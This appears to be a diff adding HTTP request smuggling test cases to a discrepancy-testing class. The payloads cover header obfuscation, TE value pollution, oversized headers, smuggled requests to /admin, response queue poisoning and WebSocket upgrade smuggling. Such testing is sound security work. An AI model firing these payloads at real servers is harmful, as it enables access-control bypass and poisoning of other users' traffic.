@@ -6140,6 +6140,98 @@ class DiscrepancyTester:
                     'Content-Length': '0'
                 },
                 'data': '0\r\n\r\nGET /admin HTTP/1.1\r\nHost: internal\r\n\r\n'
+            },
+            # TE.TE with unknown obfuscated value (PortSwigger academy):
+            # one parser ignores "Transfer-encoding: cow", the other honors
+            # the real "Transfer-Encoding: chunked" → desync.
+            {
+                'headers': [
+                    ('Transfer-Encoding', 'chunked'),
+                    ('Transfer-encoding', 'cow'),
+                    ('Content-Length', '4')
+                ],
+                'data': (
+                    '5c\r\n'
+                    'GPOST / HTTP/1.1\r\n'
+                    'Content-Length: 15\r\n\r\n'
+                    'x=1\r\n'
+                    '0\r\n\r\n'
+                )
+            },
+            # Header-name obfuscation: space before colon
+            {
+                'headers': [
+                    ('Transfer-Encoding ', 'chunked'),
+                    ('Content-Length', '6')
+                ],
+                'data': '0\r\n\r\nGET /admin HTTP/1.1\r\nHost: internal\r\n\r\n'
+            },
+            # Header-name obfuscation: tab in name
+            {
+                'headers': [
+                    ('Transfer-Encoding\t', 'chunked'),
+                    ('Content-Length', '6')
+                ],
+                'data': '0\r\n\r\nGET /admin HTTP/1.1\r\nHost: internal\r\n\r\n'
+            },
+            # TE value pollution: q-param syntax
+            {
+                'headers': {
+                    'Transfer-Encoding': 'chunked;q=1',
+                    'Content-Length': '6'
+                },
+                'data': '0\r\n\r\nGET /admin HTTP/1.1\r\nHost: internal\r\n\r\n'
+            },
+            # TE value pollution: trailing CRLF in value (double \r\n)
+            {
+                'headers': {
+                    'Transfer-Encoding': 'chunked\r\n',
+                    'Content-Length': '6'
+                },
+                'data': '0\r\n\r\nGET /admin HTTP/1.1\r\nHost: internal\r\n\r\n'
+            },
+            # Header oversizing: front-end accepts large header, back-end may
+            # truncate and miss the trailing TE → CL interpretation diverges.
+            {
+                'headers': {
+                    'X-Padding': 'A' * 8192,
+                    'Content-Length': '44',
+                    'Transfer-Encoding': 'chunked'
+                },
+                'data': '0\r\n\r\nGET /admin HTTP/1.1\r\nHost: internal\r\n\r\n'
+            },
+            # Response Queue Poisoning: smuggled body is a crafted HTTP/1.1
+            # response. Backends that feed it into the response queue
+            # answer the next victim with the attacker's body.
+            {
+                'headers': {
+                    'Content-Length': '4',
+                    'Transfer-Encoding': 'chunked'
+                },
+                'data': (
+                    '0\r\n\r\n'
+                    'HTTP/1.1 200 OK\r\n'
+                    'Content-Type: text/html\r\n'
+                    'Content-Length: 30\r\n\r\n'
+                    '<html>poisoned-internal</html>'
+                )
+            },
+            # WebSocket upgrade smuggling: trailing request forces a WS
+            # handshake on the smuggled stream.
+            {
+                'headers': {
+                    'Content-Length': '4',
+                    'Transfer-Encoding': 'chunked'
+                },
+                'data': (
+                    '0\r\n\r\n'
+                    'GET /chat HTTP/1.1\r\n'
+                    'Host: internal\r\n'
+                    'Upgrade: websocket\r\n'
+                    'Connection: Upgrade\r\n'
+                    'Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\n'
+                    'Sec-WebSocket-Version: 13\r\n\r\n'
+                )
             }
         ]
 
